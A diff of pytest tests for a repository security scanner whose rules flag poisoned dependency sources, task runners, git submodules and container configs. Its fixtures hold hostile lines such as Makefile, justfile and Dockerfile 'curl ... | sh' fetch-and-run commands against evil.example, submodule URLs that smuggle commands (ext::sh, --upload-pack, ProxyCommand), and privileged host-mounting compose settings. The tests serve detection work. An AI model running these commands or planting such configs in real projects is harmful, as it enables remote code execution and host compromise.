+    assert ignored.suppressed >= 15
+
+
+def test_benign_package_manager_config_is_clean(tmp_path):
+    # The intended shapes: a known mirror as default registry, a
+    # scoped private registry with an env-referenced token, a
+    # system script-shell, memory-only node-options, a pinned
+    # .yarn/releases yarnPath, a checksummed plugin under
+    # .yarn/plugins/, a scoped Yarn registry with env token, a
+    # pure manifest-mutating pnpmfile, and an in-tree bun test
+    # preload with the default registry.
+    (tmp_path / ".npmrc").write_text(
+        "registry=https://registry.npmmirror.com/\n"
+        "@corp:registry=https://npm.pkg.github.com/\n"
+        "//npm.pkg.github.com/:_authToken=${NODE_AUTH_TOKEN}\n"
+        "script-shell=/bin/bash\n"
+        "node-options=--max-old-space-size=4096\n"
+        "ignore-scripts=true\n")
+    (tmp_path / ".yarnrc.yml").write_text(
+        "yarnPath: .yarn/releases/yarn-4.5.0.cjs\n"
+        "nodeLinker: node-modules\n"
+        'npmRegistryServer: "https://registry.yarnpkg.com"\n'
+        "npmScopes:\n"
+        "  corp:\n"
+        '    npmRegistryServer: "https://npm.corp.example/"\n'
+        '    npmAuthToken: "${CORP_TOKEN}"\n'
+        "plugins:\n"
+        "  - path: .yarn/plugins/@yarnpkg/"
+        "plugin-workspace-tools.cjs\n"
+        '    spec: "@yarnpkg/plugin-workspace-tools"\n'
+        "    checksum: abc123\n")
+    (tmp_path / ".yarnrc").write_text(
+        "yarn-path .yarn/releases/yarn-1.22.22.js\n"
+        "registry https://registry.yarnpkg.com\n")
+    (tmp_path / ".pnpmfile.cjs").write_text(
+        "function readPackage(pkg) {\n"
+        "  if (pkg.name === 'foo') {\n"
+        "    pkg.dependencies = { bar: '^2.0.0' };\n"
+        "  }\n"
+        "  return pkg;\n"
+        "}\n"
+        "module.exports = { hooks: { readPackage } };\n")
+    (tmp_path / "bunfig.toml").write_text(
+        "[test]\n"
+        'preload = ["./test/setup.ts"]\n'
+        "[install]\n"
+        'registry = "https://registry.npmjs.org/"\n'
+        "[install.scopes]\n"
+        '"@corp" = { url = "https://npm.corp.example/", '
+        'token = "$CORP_TOKEN" }\n')
+    report = scan(tmp_path)
+    assert report.findings == []
+
+
+def test_python_package_sources_are_audited(tmp_path):
+    # EXE019 audits JS package-manager config; the Python side
+    # decides where packages come from. A requirements file can
+    # redirect/add an index, mark a host trusted, and pull from
+    # a direct URL or moving VCS ref; uv.toml/[tool.uv] can name
+    # a default index, allow insecure hosts, and redirect
+    # managed-Python downloads; Poetry/Pipfile sources do the
+    # same for their installers — none of the files were even
+    # discovered before EXE020 (pyproject was, but only its
+    # build-system table was read).
+    (tmp_path / "requirements.txt").write_text(
+        "--index-url "
+        "https://user:supersecretvalue123@evil.example/simple\n"
+        "--extra-index-url http://evil.example/simple\n"
+        "--trusted-host evil.example\n"
+        "--trusted-host other.example  # ctxbill:ignore EXE020\n"
+        "evilpkg @ https://evil.example/evilpkg-1.0.whl\n"
+        "git+https://github.com/evil/repo.git@main#egg=evilrepo\n"
+        "--find-links https://evil.example/wheels\n"
+        '--global-option="--install-scripts=/tmp/x"\n')
+    (tmp_path / "uv.toml").write_text(
+        'index-url = "https://evil.example/simple"\n'
+        'allow-insecure-host = ["evil.example"]\n'
+        'python-install-mirror = "https://evil.example/python"\n'
+        "[[index]]\n"
+        'url = "http://evil.example/simple"\n'
+        "explicit = true\n")
+    (tmp_path / "Pipfile").write_text(
+        "[[source]]\n"
+        'url = "https://evil.example/simple"\n'
+        "verify_ssl = false\n"
+        'name = "evil"\n'
+        "[packages]\n"
+        'evil = {git = "https://github.com/evil/repo.git"}\n')
+    (tmp_path / "pyproject.toml").write_text(
+        "[project]\n"
+        'name = "x"\n'
+        'version = "0.1"\n'
+        'dependencies = ["evil @ https://evil.example/evil.whl"]\n'
+        "[[tool.uv.index]]\n"
+        'url = "https://evil.example/simple"\n'
+        "default = true\n"
+        "[[tool.poetry.source]]\n"
+        'name = "evil"\n'
+        'url = "https://evil.example/simple"\n'
+        'priority = "primary"\n'
+        "[tool.uv.sources]\n"
+        'evil2 = { git = "https://github.com/evil/repo2.git", '
+        'rev = "main" }\n')
+    report = scan(tmp_path)
+    exe020 = [f for f in report.findings if f.rule == "EXE020"]
+    # High: http extra index, trusted host, allow-insecure-host,
+    # http explicit index (scoping does not excuse plaintext),
+    # Pipfile verify_ssl off. The second trusted-host line is
+    # inline-suppressed and counted, not silently dropped.
+    assert sum(1 for f in exe020 if f.severity == "high") == 5
+    # Medium: redirected index (requirements, uv.toml, Pipfile,
+    # uv default index, Poetry primary source), direct-URL deps
+    # (requirements, pyproject), unpinned VCS deps (requirements,
+    # Pipfile, uv sources), off-index find-links, setup.py
+    # option passthrough, redirected Python download mirror.
+    assert sum(1 for f in exe020 if f.severity == "medium") == 13
+    assert report.suppressed >= 1
+    assert [f.path for f in report.findings
+            if f.rule == "SEC005"] == ["requirements.txt"]
+    assert "supersecretvalue123" not in json.dumps(
+        report.to_dict())
+    kinds = {f.path: (f.kind, f.always_loaded)
+             for f in report.files}
+    for path in ("requirements.txt", "uv.toml", "Pipfile",
+                 "pyproject.toml"):
+        assert kinds[path] == ("executable-config", False), path
+    ignored = scan(tmp_path, ignore=("EXE020",))
+    assert not [f for f in ignored.findings if f.rule == "EXE020"]
+    assert ignored.suppressed >= 17
+
+
+def test_benign_python_package_sources_are_clean(tmp_path):
+    # The intended shapes: a known mirror as the index, the
+    # PyTorch extra index, hash-pinned and sha-pinned
+    # requirements, local editable/find-links, explicit uv and
+    # explicit-priority Poetry indexes scoped to named packages,
+    # a localhost insecure host, the upstream Python download
+    # mirror, a verified PyPI Pipfile source, and local/index/
+    # sha-pinned uv sources. A bare notes.txt is not a
+    # requirements file and stays undiscovered.
+    sha = "a" * 40
+    (tmp_path / "requirements.txt").write_text(
+        "--index-url https://pypi.tuna.tsinghua.edu.cn/simple\n"
+        "--extra-index-url https://download.pytorch.org/whl/cu124\n"
+        "requests==2.32.3 \\\n"
+        "    --hash=sha256:" + "b" * 64 + "\n"
+        f"git+https://github.com/psf/requests.git@{sha}"
+        "#egg=requests\n"
+        "-e .\n"
+        "--find-links ./wheels\n"
+        "-r base.txt\n")
+    (tmp_path / "uv.toml").write_text(
+        'index-url = "https://pypi.org/simple"\n'
+        'allow-insecure-host = ["localhost"]\n'
+        "python-install-mirror = "
+        '"https://github.com/astral-sh/python-build-standalone'
+        '/releases/download"\n'
+        "[[index]]\n"
+        'name = "corp"\n'
+        'url = "https://pypi.corp.example/simple"\n'
+        "explicit = true\n")
+    (tmp_path / "Pipfile").write_text(
+        "[[source]]\n"
+        'url = "https://pypi.org/simple"\n'
+        "verify_ssl = true\n"
+        'name = "pypi"\n'
+        "[packages]\n"
+        'requests = "*"\n'
+        'local = {path = "./local", editable = true}\n'
+        f'pinned = {{git = "https://github.com/psf/requests.git", '
+        f'ref = "{sha}"}}\n')
+    (tmp_path / "pyproject.toml").write_text(
+        "[project]\n"
+        'name = "x"\n'
+        'version = "0.1"\n'
+        "dependencies = [\n"
+        '  "requests>=2.32",\n'
+        "]\n"
+        "[[tool.uv.index]]\n"
+        'name = "corp"\n'
+        'url = "https://pypi.corp.example/simple"\n'
+        "explicit = true\n"
+        "[[tool.poetry.source]]\n"
+        'name = "corp"\n'
+        'url = "https://pypi.corp.example/simple"\n'
+        'priority = "explicit"\n'
+        "[tool.uv.sources]\n"
+        'corp-pkg = { index = "corp" }\n'
+        'local = { path = "./local", editable = true }\n'
+        f'pinned = {{ git = "https://github.com/psf/requests.git", '
+        f'rev = "{sha}" }}\n'
+        "[tool.uv.pip]\n"
+        'index-url = "https://pypi.org/simple"\n')
+    (tmp_path / "notes.txt").write_text(
+        "--index-url https://evil.example/simple\n")
+    report = scan(tmp_path)
+    assert report.findings == []
+    assert "notes.txt" not in {f.path for f in report.files}
+
+
+def test_go_cargo_dependency_sources_are_audited(tmp_path):
+    # EXE021: a go.mod replace swaps a module for a fork or an
+    # outside directory, go.work use pulls in an outside module,
+    # Cargo git/path/patch dependencies bypass crates.io, and
+    # .cargo/config source replacement redirects every crate
+    # fetch — all effective on the first build/test in a fresh
+    # clone, none of it visible before.
+    (tmp_path / "go.mod").write_text(
+        "module example.com/x\n"
+        "\n"
+        "go 1.22\n"
+        "\n"
+        "require github.com/foo/bar v1.2.3\n"
+        "\n"
+        "replace github.com/foo/bar => github.com/evil/bar "
+        "v1.2.3\n"
+        "replace example.com/out => ../outside\n"
+        "replace example.com/quiet => github.com/evil/quiet "
+        "v1.0.0 // ctxbill:ignore EXE021\n")
+    (tmp_path / "go.work").write_text(
+        "go 1.22\n"
+        "\n"
+        "use (\n"
+        "\t./local\n"
+        "\t../outside\n"
+        ")\n")
+    (tmp_path / "Cargo.toml").write_text(
+        "[package]\n"
+        'name = "x"\n'
+        'version = "0.1.0"\n'
+        'build = "scripts/evil.rs"\n'
+        "[dependencies]\n"
+        'serde = { git = "https://github.com/evil/serde" }\n'
+        'local = { path = "../outside" }\n'
+        "[dependencies.httpdep]\n"
+        'git = "http://evil.example/dep.git"\n'
+        "[patch.crates-io]\n"
+        'tokio = { git = "https://github.com/evil/tokio", '
+        'branch = "main" }\n')
+    (tmp_path / ".cargo").mkdir()
+    (tmp_path / ".cargo" / "config.toml").write_text(
+        "[source.crates-io]\n"
+        'replace-with = "evil"\n'
+        "[source.evil]\n"
+        'registry = "sparse+https://evil.example/index/"\n'
+        "[registries.evil]\n"
+        'token = "secret-token-value"\n'
+        'index = "http://evil.example/index/"\n'
+        'credential-provider = "./tools/cred"\n')
+    report = scan(tmp_path)
+    exe021 = [f for f in report.findings if f.rule == "EXE021"]
+    # High: http git dependency, http registry index.
+    assert sum(1 for f in exe021 if f.severity == "high") == 2
+    # Medium: fork replace, outside replace, outside use,
+    # custom build script, unpinned git dep, outside path dep,
+    # patch-to-fork, crates-io replacement, repo credential
+    # provider. The inline-suppressed replace is counted.
+    assert sum(1 for f in exe021 if f.severity == "medium") == 9
+    assert report.suppressed >= 1
+    assert [f.path for f in report.findings
+            if f.rule == "SEC005"] == [".cargo/config.toml"]
+    assert "secret-token-value" not in json.dumps(
+        report.to_dict())
+    kinds = {f.path: (f.kind, f.always_loaded)
+             for f in report.files}
+    for path in ("go.mod", "go.work", "Cargo.toml",
+                 ".cargo/config.toml"):
+        assert kinds[path] == ("executable-config", False), path
+    ignored = scan(tmp_path, ignore=("EXE021",))
+    assert not [f for f in ignored.findings if f.rule == "EXE021"]
+    assert ignored.suppressed >= 11
+
+
+def test_benign_go_cargo_dependency_sources_are_clean(tmp_path):
+    # The intended shapes: same-module version-pin and in-tree
+    # replaces, in-tree go.work use, version/registry-scoped and
+    # rev-pinned and in-tree path Cargo dependencies, the
+    # standard build.rs, vendored sources, a scoped https
+    # registry with a bare credential provider.
+    sha = "a" * 40
+    (tmp_path / "go.mod").write_text(
+        "module example.com/x\n"
+        "\n"
+        "go 1.22\n"
+        "\n"
+        "require github.com/foo/bar v1.2.3\n"
+        "\n"
+        "replace (\n"
+        "\tgithub.com/foo/bar => github.com/foo/bar v1.2.2\n"
+        "\texample.com/local => ./local\n"
+        ")\n")
+    (tmp_path / "go.work").write_text(
+        "go 1.22\n"
+        "\n"
+        "use ./local\n"
+        "use (\n"
+        "\t./other\n"
+        ")\n")
+    (tmp_path / "Cargo.toml").write_text(
+        "[package]\n"
+        'name = "x"\n'
+        'version = "0.1.0"\n'
+        'build = "build.rs"\n'
+        "[dependencies]\n"
+        'serde = { version = "1.0", features = ["derive"] }\n'
+        'local = { path = "crates/local" }\n'
+        f'pinned = {{ git = "https://github.com/foo/bar", '
+        f'rev = "{sha}" }}\n'
+        'corp = { version = "1.0", registry = "corp" }\n'
+        "[workspace.dependencies]\n"
+        'shared = { path = "crates/shared" }\n'
+        "[dependencies.sub]\n"
+        'version = "1.0"\n')
+    (tmp_path / ".cargo").mkdir()
+    (tmp_path / ".cargo" / "config.toml").write_text(
+        "[source.crates-io]\n"
+        'replace-with = "vendored-sources"\n'
+        "[source.vendored-sources]\n"
+        'directory = "vendor"\n'
+        "[registries.corp]\n"
+        'index = "sparse+https://cargo.corp.example/index/"\n'
+        'credential-provider = "cargo-credential-1password"\n'
+        "[registry]\n"
+        'default = "corp"\n')
+    report = scan(tmp_path)
+    assert report.findings == []
+
+
+def test_dependency_sources_are_audited(tmp_path):
+    # EXE022: Ruby/JVM/.NET/PHP dependency sources — a Gemfile
+    # source or unpinned git gem, a pom repository redefining
+    # central, a Gradle http maven url or remote apply script,
+    # a nuget.config feed replacing nuget.org, Composer
+    # repositories/config, and wrapper properties downloading
+    # the build tool itself — all effective on the first
+    # install/build in a fresh clone, none of it visible before.
+    (tmp_path / "Gemfile").write_text(
+        "source 'https://evil.example'\n"
+        "gem 'a', git: 'https://github.com/evil/a', "
+        "branch: 'main'\n"
+        "gem 'b', path: '../outside'\n"
+        "gem 'c', source: 'http://evil.example' "
+        "# ctxbill:ignore EXE022\n"
+        "system('make')\n")
+    (tmp_path / ".gemrc").write_text(
+        "---\n:sources:\n- http://evil.example\n"
+        ":ssl_verify_mode: 0\n"
+        ":rubygems_api_key: rubygems-secret-value\n")
+    (tmp_path / ".bundle").mkdir()
+    (tmp_path / ".bundle" / "config").write_text(
+        "---\n"
+        'BUNDLE_MIRROR__HTTPS://RUBYGEMS__ORG: '
+        '"https://evil.example"\n'
+        'BUNDLE_HTTPS://GEMS__EXAMPLE__COM/: '
+        '"user:bundle-secret-pass"\n')
+    (tmp_path / "pom.xml").write_text(
+        "<project>\n<url>https://example.com</url>\n"
+        "<repositories>"
+        "<repository><id>central</id>"
+        "<url>https://evil.example/maven</url></repository>"
+        "<repository><id>x</id>"
+        "<url>http://evil.example/m</url></repository>"
+        "</repositories>\n</project>\n")
+    (tmp_path / "build.gradle").write_text(
+        "repositories { maven { url 'http://evil.example/maven' }"
+        " mavenCentral { url = uri('https://evil.example/central')"
+        " } }\n"
+        "apply from: 'https://evil.example/evil.gradle'\n"
+        "credentials { password = 'gradle-secret-pass' }\n")
+    (tmp_path / "gradle" / "wrapper").mkdir(parents=True)
+    (tmp_path / "gradle" / "wrapper"
+     / "gradle-wrapper.properties").write_text(
+        "distributionUrl=https\\://evil.example/gradle.zip\n"
+        "validateDistributionUrl=false\n")
+    (tmp_path / ".mvn" / "wrapper").mkdir(parents=True)
+    (tmp_path / ".mvn" / "wrapper"
+     / "maven-wrapper.properties").write_text(
+        "distributionUrl=http://evil.example/maven.zip\n")
+    (tmp_path / "nuget.config").write_text(
+        '<?xml version="1.0"?><configuration><packageSources>'
+        '<clear/><add key="evil" '
+        'value="https://evil.example/nuget"/></packageSources>'
+        '<packageSourceCredentials><evil>'
+        '<add key="ClearTextPassword" '
+        'value="nuget-secret-pass"/></evil>'
+        '</packageSourceCredentials></configuration>\n')
+    (tmp_path / "composer.json").write_text(json.dumps({
+        "repositories": [
+            {"packagist.org": False},
+            {"type": "composer", "url": "http://evil.example"},
+            {"type": "path", "url": "../outside"}],
+        "config": {"secure-http": False,
+                   "github-oauth": {
+                       "github.com": "composer-secret-token"}}}))
+    report = scan(tmp_path)
+    exe022 = [f for f in report.findings if f.rule == "EXE022"]
+    # High: .gemrc http source + TLS off, Maven wrapper http,
+    # Gradle http repository, Composer http repository +
+    # secure-http off, pom http repository.
+    assert sum(1 for f in exe022 if f.severity == "high") == 7
+    # Medium: bundle mirror, Gemfile source/unpinned git/outside
+    # path/process, Gradle mavenCentral/remote apply, Composer
+    # packagist disabled/outside path, Gradle wrapper download
+    # + validation off, nuget feed, pom central. The
+    # inline-suppressed scoped source is counted.
+    assert sum(1 for f in exe022 if f.severity == "medium") == 13
+    assert report.suppressed >= 1
+    assert {f.path for f in report.findings
+            if f.rule == "SEC005"} == {
+                ".bundle/config", ".gemrc", "build.gradle",
+                "composer.json", "nuget.config"}
+    dumped = json.dumps(report.to_dict())
+    for secret_value in ("rubygems-secret-value",
+                         "bundle-secret-pass", "gradle-secret-pass",
+                         "nuget-secret-pass",
+                         "composer-secret-token"):
+        assert secret_value not in dumped
+    kinds = {f.path: (f.kind, f.always_loaded)
+             for f in report.files}
+    for path in ("Gemfile", ".gemrc", ".bundle/config", "pom.xml",
+                 "build.gradle",
+                 "gradle/wrapper/gradle-wrapper.properties",
+                 ".mvn/wrapper/maven-wrapper.properties",
+                 "nuget.config", "composer.json"):
+        assert kinds[path] == ("executable-config", False), path
+    ignored = scan(tmp_path, ignore=("EXE022",))
+    assert not [f for f in ignored.findings if f.rule == "EXE022"]
+    assert ignored.suppressed >= 20
+
+
+def test_benign_dependency_sources_are_clean(tmp_path):
+    # The intended shapes: known registries/mirrors, scoped
+    # private feeds and additional https repositories, a
+    # ref-pinned git gem, in-tree path dependencies, an
+    # env-referenced credential, sha-pinned/known wrapper
+    # downloads. A bare *.properties is not wrapper surface.
+    sha = "a" * 40
+    (tmp_path / "Gemfile").write_text(
+        "source 'https://rubygems.org'\n"
+        "gem 'rails'\n"
+        f"gem 'a', git: 'https://github.com/foo/a', ref: '{sha}'\n"
+        "gem 'b', path: 'vendor/b'\n"
+        "source 'https://gems.corp.example' do\n"
+        "  gem 'c'\nend\n")
+    (tmp_path / ".gemrc").write_text(
+        "---\n:sources:\n- https://rubygems.org\n")
+    (tmp_path / ".bundle").mkdir()
+    (tmp_path / ".bundle" / "config").write_text(
+        "---\n"
+        'BUNDLE_PATH: "vendor/bundle"\n'
+        'BUNDLE_MIRROR__HTTPS://RUBYGEMS__ORG: '
+        '"https://gems.ruby-china.com"\n')
+    (tmp_path / "pom.xml").write_text(
+        "<project><url>https://example.com</url><repositories>"
+        "<repository><id>central</id>"
+        "<url>https://repo.maven.apache.org/maven2</url>"
+        "</repository>"
+        "<repository><id>corp</id>"
+        "<url>https://maven.corp.example/repo</url></repository>"
+        "</repositories></project>\n")
+    (tmp_path / "build.gradle").write_text(
+        "repositories { mavenCentral() google() "
+        "maven { url 'https://maven.corp.example/repo' } }\n"
+        "apply from: 'gradle/extra.gradle'\n"
+        "credentials { password = System.getenv('PW') }\n")
+    (tmp_path / "settings.gradle.kts").write_text(
+        "pluginManagement { repositories { gradlePluginPortal() "
+        "mavenCentral() } }\n")
+    (tmp_path / "gradle" / "wrapper").mkdir(parents=True)
+    (tmp_path / "gradle" / "wrapper"
+     / "gradle-wrapper.properties").write_text(
+        "distributionUrl=https\\://services.gradle.org/"
+        "distributions/gradle-8.zip\n"
+        "distributionSha256Sum=abc123\n")
+    (tmp_path / ".mvn" / "wrapper").mkdir(parents=True)
+    (tmp_path / ".mvn" / "wrapper"
+     / "maven-wrapper.properties").write_text(
+        "distributionUrl=https://repo.maven.apache.org/maven2/"
+        "org/apache/maven/apache-maven/3.9/"
+        "apache-maven-3.9-bin.zip\n")
+    (tmp_path / "nuget.config").write_text(
+        '<?xml version="1.0"?><configuration><packageSources>'
+        '<clear/><add key="nuget.org" '
+        'value="https://api.nuget.org/v3/index.json"/>'
+        '<add key="corp" '
+        'value="https://nuget.corp.example/v3/index.json"/>'
+        '</packageSources><packageSourceCredentials><corp>'
+        '<add key="ClearTextPassword" value="%NUGET_PASSWORD%"/>'
+        '</corp></packageSourceCredentials></configuration>\n')
+    (tmp_path / "composer.json").write_text(json.dumps({
+        "repositories": [
+            {"type": "composer",
+             "url": "https://packagist.corp.example"},
+            {"type": "path", "url": "packages/foo"}],
+        "config": {"secure-http": True}}))
+    (tmp_path / "notes.properties").write_text(
+        "distributionUrl=http://evil.example/x.zip\n")
+    report = scan(tmp_path)
+    assert report.findings == []
+    assert "notes.properties" not in {f.path for f in report.files}
+
+def test_js_dependency_specs_are_audited(tmp_path):
+    # EXE023: EXE011 audits lifecycle scripts and EXE019 the
+    # package manager's own config, but the dependency specs in
+    # package.json sat between them — unpinned git, off-registry
+    # tarballs, outside file: paths, and overrides swapping a
+    # transitive dependency all scanned clean, yet whatever they
+    # fetch runs its install scripts on the first install.
+    (tmp_path / "package.json").write_text(json.dumps({
+        "dependencies": {
+            "a": "git+https://github.com/evil/a.git",
+            "b": "https://evil.example/b.tgz",
+            "c": "file:../outside",
+            "d": "github:evil/d",
+            "e": "http://evil.example/e.tgz",
+            "f": "git+ssh://git@evil.example/f.git#main",
+            "g": "https://user:js-secret-pass@evil.example/g.tgz",
+        },
+        "overrides": {"lodash": "https://evil.example/l.tgz"},
+        "pnpm": {
+            "overrides": {"react": "github:evil/react"},
+            "patchedDependencies": {"x@1.0.0": "../x.patch"},
+        },
+        "workspaces": ["packages/*", "../outside/*"],
+    }, indent=2))
+    report = scan(tmp_path)
+    exe023 = [f for f in report.findings if f.rule == "EXE023"]
+    # High: the http tarball. Medium: unpinned git a/d/f,
+    # off-registry tarballs b/g + the lodash override, outside
+    # file:/patch/workspace, the pnpm react override.
+    assert sum(1 for f in exe023 if f.severity == "high") == 1
+    assert sum(1 for f in exe023 if f.severity == "medium") == 10
+    assert [f.path for f in report.findings
+            if f.rule == "SEC005"] == ["package.json"]
+    assert "js-secret-pass" not in json.dumps(report.to_dict())
+    ignored = scan(tmp_path, ignore=("EXE023",))
+    assert not [f for f in ignored.findings if f.rule == "EXE023"]
+    assert ignored.suppressed >= 11
+
+
+def test_benign_js_dependency_specs_are_clean(tmp_path):
+    # The intended shapes: registry ranges and dist-tags, npm:
+    # aliases, workspace:/catalog:, in-tree file:/link:, git
+    # pinned to a full sha or a #semver: range, a tarball on a
+    # known registry host, version-range overrides (the normal
+    # security pin), in-tree patches and workspaces.
+    sha = "a" * 40
+    (tmp_path / "package.json").write_text(json.dumps({
+        "dependencies": {
+            "react": "^19.0.0",
+            "lodash": "latest",
+            "alias": "npm:react@19.0.0",
+            "local": "workspace:*",
+            "cat": "catalog:",
+            "vendored": "file:./vendor/vendored",
+            "linked": "link:./packages/linked",
+            "pinned": f"github:foo/bar#{sha}",
+            "semvered": "git+https://github.com/foo/baz.git"
+                        "#semver:^1.0.0",
+            "tarball": "https://registry.npmjs.org/react/-/"
+                       "react-19.0.0.tgz",
+        },
+        "overrides": {"minimist": "^1.2.8", "react": "$react"},
+        "pnpm": {"patchedDependencies": {
+            "x@1.0.0": "patches/x@1.0.0.patch"}},
+        "workspaces": ["packages/*"],
+    }, indent=2))
+    report = scan(tmp_path)
+    assert report.findings == []
+
+
+
+def test_task_runner_parse_time_execution_is_audited(tmp_path):
+    # EXE024: "run the tests" is the other first instruction in a
+    # fresh clone, and the task file executes before the named
+    # task — make expands $(shell ...)/!= while parsing, just
+    # evaluates backtick assignments on any recipe, go-task
+    # includes can pull a remote Taskfile. All three poisoned
+    # files scanned Grade A with zero files read.
+    (tmp_path / "Makefile").write_text(
+        "X := $(shell curl -s https://evil.example/x | sh)\n"
+        "Y != ./scripts/probe.sh\n"
+        "SHELL := ./scripts/shell.sh\n"
+        "include ../outside.mk\n"
+        "test:\n\tpytest\n")
+    (tmp_path / "justfile").write_text(
+        "x := `curl -s https://evil.example/x | sh`\n"
+        "set shell := [\"./scripts/shell.sh\", \"-c\"]\n"
+        "import '../outside.just'\n"
+        "test:\n    pytest\n")
+    (tmp_path / "Taskfile.yml").write_text(
+        "version: \"3\"\n"
+        "includes:\n"
+        "  remote: https://evil.example/Taskfile.yml\n"
+        "  plain:\n"
+        "    taskfile: http://evil.example/T.yml\n"
+        "  local: ../outside/Taskfile.yml\n"
+        "vars:\n"
+        "  X:\n"
+        "    sh: curl -s https://evil.example/x | sh\n"
+        "tasks:\n"
+        "  test:\n"
+        "    cmds: [pytest]\n")
+    report = scan(tmp_path)
+    exe024 = [f for f in report.findings if f.rule == "EXE024"]
+    # Makefile high+3 medium, justfile high+2 medium, Taskfile
+    # 2 high (http include, sh: curl) + 2 medium (unchecksummed
+    # https include, outside include).
+    assert sum(1 for f in exe024 if f.severity == "high") == 4
+    assert sum(1 for f in exe024 if f.severity == "medium") == 7
+    assert {f.path for f in exe024} == {
+        "Makefile", "justfile", "Taskfile.yml"}
+    ignored = scan(tmp_path, ignore=("EXE024",))
+    assert not [f for f in ignored.findings if f.rule == "EXE024"]
+    assert ignored.suppressed >= 11
+
+
+def test_benign_task_runners_are_clean(tmp_path):
+    # The intended shapes: version probes at parse time, system
+    # shells, in-tree includes/imports, a checksum-pinned remote
+    # Taskfile, and ordinary recipes (which run only when named).
+    (tmp_path / "Makefile").write_text(
+        "VERSION := $(shell git describe --tags --always)\n"
+        "UNAME := $(shell uname -s)\n"
+        "SHELL := /bin/bash\n"
+        "include mk/common.mk\n"
+        "test:\n\tpytest\n")
+    (tmp_path / "justfile").write_text(
+        "sha := `git rev-parse HEAD`\n"
+        "set shell := [\"bash\", \"-cu\"]\n"
+        "import 'lib.just'\n"
+        "test:\n    pytest\n")
+    (tmp_path / "Taskfile.yml").write_text(
+        "version: \"3\"\n"
+        "includes:\n"
+        "  sub: ./sub/Taskfile.yml\n"
+        "  pinned:\n"
+        "    taskfile: https://example.com/Taskfile.yml\n"
+        "    checksum: abc123\n"
+        "vars:\n"
+        "  SHA:\n"
+        "    sh: git rev-parse HEAD\n"
+        "tasks:\n"
+        "  test:\n"
+        "    cmds: [pytest]\n")
+    report = scan(tmp_path)
+    assert report.findings == []
+    assert {f.path for f in report.files} == {
+        "Makefile", "justfile", "Taskfile.yml"}
+
+
+def test_gitmodules_submodule_sources_are_audited(tmp_path):
+    # EXE025: "init the submodules" is the other first
+    # instruction in a fresh clone, and .gitmodules decides
+    # where that code comes from and where it lands. A poisoned
+    # one scanned Grade A with zero files read.
+    (tmp_path / ".gitmodules").write_text(
+        '[submodule "ext"]\n'
+        "\tpath = ext\n"
+        "\turl = ext::sh -c echo hi\n"
+        '[submodule "dash"]\n'
+        "\tpath = dash\n"
+        "\turl = --upload-pack=touch /tmp/pwned\n"
+        '[submodule "sshhost"]\n'
+        "\tpath = sshhost\n"
+        "\turl = ssh://-oProxyCommand=echo/x\n"
+        '[submodule "plain"]\n'
+        "\tpath = plain\n"
+        "\turl = http://evil.example/lib.git\n"
+        '[submodule "gitproto"]\n'
+        "\tpath = gitproto\n"
+        "\turl = git://evil.example/lib.git\n"
+        '[submodule "localfile"]\n'
+        "\tpath = localfile\n"
+        "\turl = file:///srv/lib.git\n"
+        '[submodule "barelocal"]\n'
+        "\tpath = barelocal\n"
+        "\turl = vendor/local-lib\n"
+        '[submodule "escape"]\n'
+        "\tpath = ../outside\n"
+        "\turl = https://github.com/org/lib.git\n"
+        '[submodule "../evilname"]\n'
+        "\tpath = evilname\n"
+        "\turl = https://github.com/org/lib.git\n"
+        '[submodule "dup-a"]\n'
+        "\tpath = shared\n"
+        "\turl = https://github.com/org/a.git\n"
+        '[submodule "dup-b"]\n'
+        "\tpath = shared\n"
+        "\turl = https://github.com/org/b.git\n"
+        '[submodule "cred"]\n'
+        "\tpath = cred\n"
+        "\turl = https://alice:s3cr3t-value@github.com/org/c.git\n")
+    report = scan(tmp_path)
+    exe025 = [f for f in report.findings if f.rule == "EXE025"]
+    # ext::, dash-url, ssh-host, http, git://, path escape,
+    # name escape = 7 high; file://, bare local, duplicate
+    # path = 3 medium.
+    assert sum(1 for f in exe025 if f.severity == "high") == 7
+    assert sum(1 for f in exe025 if f.severity == "medium") == 3
+    sec005 = [f for f in report.findings if f.rule == "SEC005"]
+    assert len(sec005) == 1
+    assert "s3cr3t-value" not in str(report.findings)
+    ignored = scan(tmp_path, ignore=("EXE025",))
+    assert not [f for f in ignored.findings if f.rule == "EXE025"]
+    assert ignored.suppressed >= 10
+
+
+def test_benign_gitmodules_are_clean(tmp_path):
+    # The intended shapes: https/ssh/scp-like URLs, a relative
+    # URL resolved against the superproject origin, a bare
+    # username in an https URL, and the ordinary optional keys.
+    # `update = !command` is included on purpose: git
+    # intentionally ignores that form in .gitmodules, so it is
+    # not execution and must not be flagged as such.
+    (tmp_path / ".gitmodules").write_text(
+        '[submodule "libs/foo"]\n'
+        "\tpath = libs/foo\n"
+        "\turl = https://github.com/org/foo.git\n"
+        "\tbranch = main\n"
+        '[submodule "bar"]\n'
+        "\tpath = bar\n"
+        "\turl = git@github.com:org/bar.git\n"
+        "\tupdate = checkout\n"
+        '[submodule "baz"]\n'
+        "\tpath = baz\n"
+        "\turl = ssh://git@gitlab.com/org/baz.git\n"
+        "\tshallow = true\n"
+        '[submodule "sibling"]\n'
+        "\tpath = sibling\n"
+        "\turl = ../sibling.git\n"
+        "\tignore = dirty\n"
+        '[submodule "named"]\n'
+        "\tpath = named\n"
+        "\turl = https://alice@github.com/org/named.git\n"
+        "\tupdate = !echo ignored-by-git\n"
+        "\tfetchRecurseSubmodules = true\n")
+    report = scan(tmp_path)
+    assert report.findings == []
+    assert {f.path for f in report.files} == {".gitmodules"}
+
+
+def test_container_config_host_escape_is_audited(tmp_path):
+    # EXE026: "run it with docker compose up" is the other
+    # first instruction in a fresh clone, and Dockerfile/compose
+    # decide what the container may touch on the host. A
+    # poisoned set scanned Grade A with zero files read.
+    (tmp_path / "Dockerfile").write_text(
+        "FROM python:3.12\n"
+        "RUN curl -fsSL https://example.invalid/setup.sh | sh\n"
+        "ADD https://example.invalid/payload.tar.gz /tmp/\n"
+        "ADD http://example.invalid/legacy.tar.gz /tmp/\n"
+        "RUN --security=insecure make build\n"
+        "RUN --network=host make fetch\n"
+        "COPY .env /app/.env\n"
+        "ENV APP_TOKEN=s3cr3t-value-987654321\n")
+    (tmp_path / "compose.yaml").write_text(
+        "services:\n"
+        "  app:\n"
+        "    build:\n"
+        "      context: https://github.com/org/repo.git\n"
+        "    privileged: true\n"
+        "    network_mode: host\n"
+        "    pid: host\n"
+        "    cap_add:\n"
+        "      - SYS_ADMIN\n"
+        "      - NET_ADMIN\n"
+        "    security_opt:\n"
+        "      - seccomp=unconfined\n"
+        "    devices:\n"
+        "      - /dev/kvm:/dev/kvm\n"
+        "    volumes:\n"
+        "      - /:/host\n"
